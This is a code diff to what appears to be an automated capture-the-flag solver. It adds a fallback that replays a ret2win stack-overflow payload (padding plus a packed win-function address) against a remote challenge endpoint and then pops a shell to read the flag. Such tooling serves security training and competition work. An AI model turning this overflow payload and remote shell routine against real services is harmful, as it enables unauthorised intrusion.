@@ -1,6 +1,8 @@
 from __future__ import annotations
 
+import struct
 import textwrap
+import time
 from dataclasses import dataclass, field
 from pathlib import Path
 
@@ -10,6 +12,7 @@ from triage_web.analysis import (
     has_win_name,
     overflow_sites,
 )
+from triage_web.autopwn.remote_session import RemoteSession, ShellFlagResult, pop_shell_and_read_flag
 from triage_web.autopwn.runner import extract_flags, run_script, target_kind
 from triage_web.engine import Disassembler
 from triage_web.loader import BinaryLoader
@@ -86,11 +89,44 @@ def solve_ret2win(
                 result.reason = f"connected to {host}:{port} but the exploit produced no flag (rc={proc.returncode})"
             else:
                 result.reason = f"exploit ran but produced no flag (rc={proc.returncode}); output:\n{proc.text[:400]}"
+            # The pwntools script already ran once against the endpoint (proc
+            # above); if it did not come back with a flag, replay the payload
+            # through an interactive session so a live shell banner plus
+            # follow-up reads get a chance to surface it.
+            if port is not None and server_cmd is None and not result.ok and proc.runnable:
+                replay_budget = min(10.0, max(4.0, timeout * 0.2))
+                replay = _replay_and_read_flag(host, port, offset, win_addr, info["bits"], timeout=replay_budget)
+                result.log.append(f"session replay: {replay.reason or 'collected a flag'}")
+                if replay.ok and replay.flag:
+                    result.ok, result.flag = True, replay.flag
+                    result.reason = f"session replay at {host}:{port} collected the remote flag"
         else:
             result.reason = f"{info['arch']} target: script generated; run it where the binary executes"
         return result
     finally:
         ldr.close()
+
+
+def _replay_and_read_flag(
+    host: str,
+    port: int,
+    offset: int,
+    win_addr: int,
+    bits: int,
+    *,
+    timeout: float = 10.0,
+) -> ShellFlagResult:
+    """Replay the local solve's payload against the live endpoint and let
+    pop_shell_and_read_flag collect whatever a shell there prints."""
+    session = RemoteSession()
+    try:
+        session.connect(host, port, deadline=time.monotonic() + timeout)
+        session.send_line(b"A" * offset + struct.pack("<Q" if bits == 64 else "<I", win_addr))
+        return pop_shell_and_read_flag(session, timeout=max(4.0, timeout - 2.0))
+    except (OSError, ValueError) as exc:
+        return ShellFlagResult(False, reason=f"{host}:{port}: session replay failed: {exc}")
+    finally:
+        session.close()
 
 
 def _mk_disasm(info) -> Disassembler | None:
